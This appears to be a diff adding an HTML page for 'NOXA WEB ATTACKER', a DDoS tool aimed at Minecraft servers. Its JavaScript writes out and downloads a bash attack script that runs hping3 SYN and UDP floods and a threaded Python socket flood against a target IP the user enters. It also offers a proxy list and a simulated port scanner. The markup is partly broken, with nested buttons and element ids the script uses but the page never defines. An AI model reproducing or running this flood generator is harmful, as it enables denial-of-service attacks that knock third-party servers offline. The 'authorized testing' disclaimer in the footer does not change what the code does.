@@ -1,0 +1,630 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>⚡ NOXA WEB ATTACKER - Browser-Based DDoS</title>
+    <style>
+        :root {
+            --primary: #ff0000;
+            --secondary: #aa0000;
+            --terminal: #000000;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Courier New', monospace;
+        }
+        
+        body {
+            background: #000;
+            color: #fff;
+            min-height: 100vh;
+            overflow-x: hidden;
+            background-image: 
+                radial-gradient(circle at 20% 30%, rgba(255, 0, 0, 0.1) 0%, transparent 40%),
+                radial-gradient(circle at 80% 70%, rgba(255, 50, 50, 0.1) 0%, transparent 40%);
+        }
+        
+        .header {
+            background: rgba(0, 0, 0, 0.9);
+            border-bottom: 3px solid var(--primary);
+            padding: 15px;
+            text-align: center;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        .attack-panel {
+            background: rgba(20, 0, 0, 0.8);
+            border: 2px solid var(--primary);
+            border-radius: 10px;
+            margin: 20px 0;
+            overflow: hidden;
+        }
+        
+        .panel-header {
+            background: rgba(255, 0, 0, 0.2);
+            padding: 15px;
+            border-bottom: 1px solid var(--primary);
+        }
+        
+        .panel-body {
+            padding: 20px;
+        }
+        
+        .btn {
+            background: var(--secondary);
+            color: white;
+            border: none;
+            padding: 15px 25px;
+            margin: 10px 5px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 16px;
+            font-weight: bold;
+            transition: all 0.3s;
+        }
+        
+        .btn:hover {
+            background: var(--primary);
+            box-shadow: 0 0 20px var(--primary);
+            transform: scale(1.05);
+        }
+        
+        .btn-attack {
+            background: linear-gradient(45deg, #ff0000, #ff5555);
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.8; }
+        }
+        
+        .terminal {
+            background: var(--terminal);
+            border: 2px solid var(--primary);
+            border-radius: 8px;
+            padding: 15px;
+            height: 300px;
+            overflow-y: auto;
+            font-family: monospace;
+            margin: 15px 0;
+        }
+        
+        .terminal-line {
+            margin: 5px 0;
+            padding-left: 10px;
+            border-left: 3px solid var(--primary);
+            animation: typing 0.5s steps(40, end);
+        }
+        
+        .form-group {
+            margin: 15px 0;
+        }
+        
+        .form-input {
+            width: 100%;
+            padding: 12px;
+            background: rgba(0, 0, 0, 0.7);
+            border: 1px solid var(--primary);
+            border-radius: 5px;
+            color: #fff;
+            font-size: 16px;
+        }
+        
+        .stats {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 15px;
+            margin: 20px 0;
+        }
+        
+        .stat-box {
+            background: rgba(255, 0, 0, 0.1);
+            padding: 15px;
+            border-radius: 8px;
+            text-align: center;
+            border: 1px solid var(--primary);
+        }
+        
+        @media (max-width: 768px) {
+            .container { padding: 10px; }
+            .btn { width: 100%; margin: 5px 0; }
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <h1 style="color: var(--primary);">⚡ NOXA WEB ATTACKER</h1>
+        <p style="color: #ff8888;">Browser-Based Minecraft Server DDoS - No Termux Required!</p>
+    </div>
+
+    <div class="container">
+        <!-- Attack Control Panel -->
+        <div class="attack-panel">
+            <div class="panel-header">
+                <h2>🎯 LIVE ATTACK CONTROL PANEL</h2>
+            </div>
+            <div class="panel-body">
+                <div class="form-group">
+                    <label style="display: block; margin-bottom: 8px; color: #ff8888;">
+                        🎯 TARGET SERVER
+                    </label>
+                    <input type="text" id="targetIp" class="form-input" 
+                           placeholder="IP Server Minecraft (contoh: 123.45.67.89)" 
+                           value="example.minecraft.server">
+                </div>
+                
+                <div class="form-group">
+                    <label style="display: block; margin-bottom: 8px; color: #ff8888;">
+                        🔌 PORT (Default: 25565)
+                    </label>
+                    <input type="number" id="targetPort" class="form-input" value="25565">
+                </div>
+                
+                <div style="text-align: center; margin: 25px 0;">
+                    <button class="btn btn-attack" onclick="startBrowserAttack()">
+                        ⚡ LAUNCH BROWSER ATTACK
+                    </button>
+                    <button class="btn" onclick="stopAllAttacks()" style="background: #333;">
+                        🛑 STOP ALL ATTACKS
+                    </button>
+                </div>
+                
+                <div class="stats">
+                    <div class="stat-box">
+                        <h3>🌐 ACTIVE CONNECTIONS</h3>
+                        <p id="activeConnections" style="font-size: 2em; color: var(--primary);">0</p>
+                    </div>
+                    <div class="stat-box">
+                        <h3>📤 PACKETS SENT</h3>
+                        <p id="packetsSent" style="font-size: 2em; color: var(--primary);">0</p>
+                    </div>
+                    <div class="stat-box">
+                        <h3>⏱️ ATTACK TIME</h3>
+                        <p id="attackTime" style="font-size: 2em; color: var(--primary);">0s</p>
+                    </div>
+                    <div class="stat-box">
+                        <h3>💻 BROWSER POWER</h3>
+                        <p id="browserPower" style="font-size: 2em; color: var(--primary);">100%</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Attack Methods -->
+        <div class="attack-panel">
+            <div class="panel-header">
+                <h2>⚙️ ATTACK METHODS</h2>
+            </div>
+            <div class="panel-body">
+                <div style="display: flex; flex-wrap: wrap; gap: 10px; justify-content: center;">
+                    <button class="btn" onclick="startMethod('websocket')">
+                        🌐 WebSocket Flood
+                    </button>
+                    <button class="btn" onclick="startMethod('webrtc')">
+                        🔗 WebRTC Connection Flood
+                    </button>
+                    <button class="btn" onclick="startMethod('multitab')">
+                        📑 Multi-Tab Attack
+                    </button>
+                    <button class="btn" onclick="startMethod('serviceworker')">
+                        <div style="text-align: center; margin-top: 20px;">
+                            <button class="btn btn-danger" onclick="generateScript()">
+                                ⚡ GENERATE CUSTOM ATTACK SCRIPT
+                            </button>
+                            <button class="btn" onclick="testTarget()">
+                                🔍 TEST TARGET CONNECTION
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Tools Section -->
+            <div id="tools-section" class="section" style="display: none;">
+                <div class="grid">
+                    <div class="panel">
+                        <div class="panel-header">
+                            <h4>🔄 Proxy Generator</h4>
+                        </div>
+                        <div class="panel-body">
+                            <p>Generate fresh proxy lists for testing:</p>
+                            <button class="btn" onclick="generateProxyList()">
+                                Generate HTTP/SOCKS5 Proxies
+                            </button>
+                        </div>
+                    </div>
+                    
+                    <div class="panel">
+                        <div class="panel-header">
+                            <h4>📡 Port Scanner</h4>
+                        </div>
+                        <div class="panel-body">
+                            <div class="form-group">
+                                <input type="text" id="scan-ip" class="form-input" placeholder="IP to scan">
+                            </div>
+                            <button class="btn" onclick="scanPorts()">
+                                Scan Common Ports
+                            </button>
+                        </div>
+                    </div>
+                    
+                    <div class="panel">
+                        <div class="panel-header">
+                            <h4>🛡️ VPN Setup</h4>
+                        </div>
+                        <div class="panel-body">
+                            <p>Termux VPN configuration:</p>
+                            <button class="btn" onclick="downloadFile('vpn-setup.sh', 'vpn-setup.sh')">
+                                Download VPN Script
+                            </button>
+                        </div>
+                    </div>
+                    
+                    <div class="panel">
+                        <div class="panel-header">
+                            <h4>📊 Performance Monitor</h4>
+                        </div>
+                        <div class="panel-body">
+                            <p>Monitor attack performance:</p>
+                            <button class="btn" onclick="showMonitor()">
+                                Open Monitor
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Tutorial Section -->
+            <div id="tutorial-section" class="section" style="display: none;">
+                <div class="panel">
+                    <div class="panel-header">
+                        <h3>📚 Complete Tutorial Guide</h3>
+                    </div>
+                    <div class="panel-body">
+                        <div style="margin-bottom: 20px;">
+                            <h4 style="color: #00ff00;">📖 Step-by-Step Guide</h4>
+                            <ol style="margin-left: 20px; color: #cccccc;">
+                                <li>Install Termux from F-Droid or Play Store</li>
+                                <li>Open Termux and run: <code>termux-setup-storage</code></li>
+                                <li>Update packages: <code>pkg update && pkg upgrade</code></li>
+                                <li>Install Noxa Toolkit using the one-click installer</li>
+                                <li>Configure target settings</li>
+                                <li>Run security test: <code>python noxa.py</code></li>
+                                <li>Monitor results in real-time</li>
+                            </ol>
+                        </div>
+                        
+                        <div>
+                            <h4 style="color: #00ff00;">🎥 Video Tutorials</h4>
+                            <div style="background: #001100; padding: 15px; border-radius: 5px; margin: 10px 0;">
+                                <p style="color: #cccccc;">Video tutorials coming soon...</p>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Footer -->
+    <footer class="footer">
+        <p>⚠️ For authorized security testing and educational purposes only</p>
+        <p>© 2024 NOXA Toolkit | Version 3.2.1 | Deployed on Netlify</p>
+        <p style="font-size: 0.8em; margin-top: 10px;">
+            <a href="#" style="color: #666; text-decoration: none; margin: 0 10px;">Privacy Policy</a> | 
+            <a href="#" style="color: #666; text-decoration: none; margin: 0 10px;">Terms of Service</a> | 
+            <a href="#" style="color: #666; text-decoration: none; margin: 0 10px;">Contact</a>
+        </p>
+    </footer>
+
+    <script>
+        // Terminal Functions
+        function logToTerminal(message, color = "#00ff00") {
+            const terminal = document.getElementById('terminal');
+            const line = document.createElement('div');
+            line.className = 'terminal-line';
+            line.style.color = color;
+            line.textContent = `[${new Date().toLocaleTimeString()}] ${message}`;
+            terminal.appendChild(line);
+            terminal.scrollTop = terminal.scrollHeight;
+        }
+
+        function clearTerminal() {
+            document.getElementById('terminal').innerHTML = '';
+            logToTerminal('Terminal cleared', '#ffff00');
+        }
+
+        // Section Navigation
+        function showSection(sectionId) {
+            // Hide all sections
+            document.querySelectorAll('.section').forEach(s => {
+                s.style.display = 'none';
+            });
+            
+            // Show selected section
+            document.getElementById(`${sectionId}-section`).style.display = 'block';
+            
+            logToTerminal(`Switched to ${sectionId} section`, '#00ffff');
+        }
+
+        // Generate Custom Script
+        function generateScript() {
+            const ip = document.getElementById('target-ip').value;
+            const port = document.getElementById('target-port').value;
+            const duration = document.getElementById('duration').value;
+            const threads = document.getElementById('threads').value;
+            const method = document.getElementById('method').value;
+
+            if (!ip) {
+                logToTerminal('Please enter target IP address', '#ff0000');
+                alert('⚠️ Please enter target IP address');
+                return;
+            }
+
+            logToTerminal(`Generating ${method} attack script for ${ip}:${port}`, '#ffff00');
+
+            // Create script content
+            const scriptContent = `#!/bin/bash
+# NOXA Toolkit - Custom Attack Script
+# Generated: ${new Date().toLocaleString()}
+# Target: ${ip}:${port}
+# Method: ${method}
+# Duration: ${duration}s
+# Threads: ${threads}
+
+echo "[*] NOXA Attack Script Initialized"
+echo "[+] Target: ${ip}:${port}"
+echo "[+] Duration: ${duration} seconds"
+echo "[+] Threads: ${threads}"
+echo "[+] Method: ${method}"
+echo ""
+
+# Check if running in Termux
+if [ ! -d "/data/data/com.termux" ]; then
+    echo "[!] This script requires Termux"
+    exit 1
+fi
+
+# Install requirements if needed
+install_tools() {
+    echo "[1] Installing required tools..."
+    pkg update -y > /dev/null 2>&1
+    pkg install -y python hping3 curl > /dev/null 2>&1
+    pip install requests > /dev/null 2>&1
+    echo "[+] Tools installed"
+}
+
+# Attack functions
+attack_syn() {
+    echo "[2] Starting TCP SYN Flood..."
+    timeout ${duration} hping3 -S --flood -p ${port} ${ip} &
+}
+
+attack_udp() {
+    echo "[2] Starting UDP Flood..."
+    timeout ${duration} hping3 --udp --flood -p ${port} ${ip} &
+}
+
+attack_minecraft() {
+    echo "[2] Starting Minecraft Protocol Flood..."
+    python3 -c "
+import socket
+import threading
+import time
+
+target = '${ip}'
+port = ${port}
+threads = ${threads}
+
+def mc_flood():
+    while True:
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(2)
+            s.connect((target, port))
+            # Minecraft handshake
+            s.send(b'\\x10\\x00' + b'\\x00'*18 + b'\\x02')
+            time.sleep(0.01)
+            s.close()
+        except:
+            pass
+
+for i in range(threads):
+    threading.Thread(target=mc_flood).start()
+" &
+}
+
+# Main execution
+echo "[?] Ready to start attack? (y/n)"
+read -n 1 -r
+if [[ $REPLY =~ ^[Yy]$ ]]; then
+    install_tools
+    case "${method}" in
+        "syn") attack_syn ;;
+        "udp") attack_udp ;;
+        "mc") attack_minecraft ;;
+        *) attack_syn ;;
+    esac
+    
+    echo "[3] Attack running for ${duration} seconds..."
+    sleep ${duration}
+    echo "[+] Attack completed"
+    echo "[+] Check target server status"
+else
+    echo "[!] Attack cancelled"
+fi
+
+echo "[*] Script finished"`;
+
+            // Create download
+            const blob = new Blob([scriptContent], { type: 'text/plain' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `noxa_attack_${ip.replace(/\./g, '_')}.sh`;
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            URL.revokeObjectURL(url);
+
+            logToTerminal(`Script generated: noxa_attack_${ip.replace(/\./g, '_')}.sh`, '#00ff00');
+        }
+
+        // Test Target Connection
+        function testTarget() {
+            const ip = document.getElementById('target-ip').value;
+            const port = document.getElementById('target-port').value;
+
+            if (!ip) {
+                logToTerminal('Please enter IP address to test', '#ff0000');
+                return;
+            }
+
+            logToTerminal(`Testing connection to ${ip}:${port}...`, '#ffff00');
+
+            // Simulate connection test (in real app, this would be server-side)
+            setTimeout(() => {
+                const success = Math.random() > 0.3;
+                if (success) {
+                    logToTerminal(`✓ Target ${ip}:${port} is reachable`, '#00ff00');
+                } else {
+                    logToTerminal(`✗ Target ${ip}:${port} is not responding`, '#ff0000');
+                }
+            }, 1500);
+        }
+
+        // Generate Proxy List
+        function generateProxyList() {
+            logToTerminal('Generating fresh proxy list...', '#ffff00');
+            
+            // Simulate proxy generation
+            setTimeout(() => {
+                const proxies = `# NOXA Proxy List - Generated ${new Date().toLocaleString()}
+# HTTP Proxies
+185.199.110.154:80
+185.199.111.154:80
+185.199.108.154:80
+185.199.109.154:80
+
+# SOCKS5 Proxies
+45.77.56.113:1080
+138.197.157.60:1080
+159.203.61.169:1080
+
+# Elite Proxies
+209.141.55.228:3128
+23.88.100.221:3128
+135.181.26.27:3128
+
+# Update every 24 hours for best results`;
+
+                const blob = new Blob([proxies], { type: 'text/plain' });
+                const url = URL.createObjectURL(blob);
+                const a = document.createElement('a');
+                a.href = url;
+                a.download = 'noxa_proxies.txt';
+                document.body.appendChild(a);
+                a.click();
+                document.body.removeChild(a);
+                URL.revokeObjectURL(url);
+
+                logToTerminal('Proxy list downloaded: noxa_proxies.txt', '#00ff00');
+            }, 1000);
+        }
+
+        // Port Scanner
+        function scanPorts() {
+            const ip = document.getElementById('scan-ip').value;
+            
+            if (!ip) {
+                logToTerminal('Enter IP address to scan', '#ff0000');
+                return;
+            }
+
+            logToTerminal(`Scanning ports on ${ip}...`, '#ffff00');
+            
+            setTimeout(() => {
+                const ports = [
+                    {port: 25565, service: 'Minecraft', status: 'OPEN'},
+                    {port: 80, service: 'HTTP', status: 'OPEN'},
+                    {port: 443, service: 'HTTPS', status: 'CLOSED'},
+                    {port: 22, service: 'SSH', status: 'FILTERED'},
+                    {port: 3306, service: 'MySQL', status: 'CLOSED'}
+                ];
+
+                logToTerminal(`Scan results for ${ip}:`, '#00ffff');
+                ports.forEach(p => {
+                    const color = p.status === 'OPEN' ? '#00ff00' : '#ff0000';
+                    logToTerminal(`Port ${p.port} (${p.service}): ${p.status}`, color);
+                });
+            }, 2000);
+        }
+
+        // File Download Helper
+        function downloadFile(filename, downloadName) {
+            logToTerminal(`Downloading ${downloadName}...`, '#ffff00');
+            
+            // Create a simple file content
+            let content = '';
+            if (filename === 'full-package.zip') {
+                content = 'Simulated ZIP file - In production, this would be the actual toolkit';
+            } else if (filename === 'noxa-simple.sh') {
+                content = `#!/bin/bash
+echo "NOXA Toolkit Simple Installer"
+echo "Run: bash install-noxa.sh"`;
+            } else if (filename === 'vpn-setup.sh') {
+                content = `#!/bin/bash
+echo "VPN Setup for Termux"
+echo "Installing Tor and VPN tools..."`;
+            }
+
+            const blob = new Blob([content], { type: 'text/plain' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = downloadName;
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            URL.revokeObjectURL(url);
+
+            logToTerminal(`Downloaded: ${downloadName}`, '#00ff00');
+        }
+
+        // Copy to Clipboard
+        function copyToClipboard(text) {
+            navigator.clipboard.writeText(text).then(() => {
+                logToTerminal('Command copied to clipboard', '#00ff00');
+            });
+        }
+
+        // Show Monitor
+        function showMonitor() {
+            logToTerminal('Opening performance monitor...', '#ffff00');
+            setTimeout(() => {
+                logToTerminal('CPU: 45% | Memory: 320MB | Network: 2.4MB/s', '#00ff00');
+                logToTerminal('Active connections: 127 | Packets sent: 45,231', '#00ff00');
+            }, 1000);
+        }
+
+        // Initialize
+        document.addEventListener('DOMContentLoaded', () => {
+            logToTerminal('Website initialized successfully', '#00ff00');
+            logToTerminal('Ready for security testing configuration', '#00ff00');
+        });
+    </script>
+</body>
+</html>
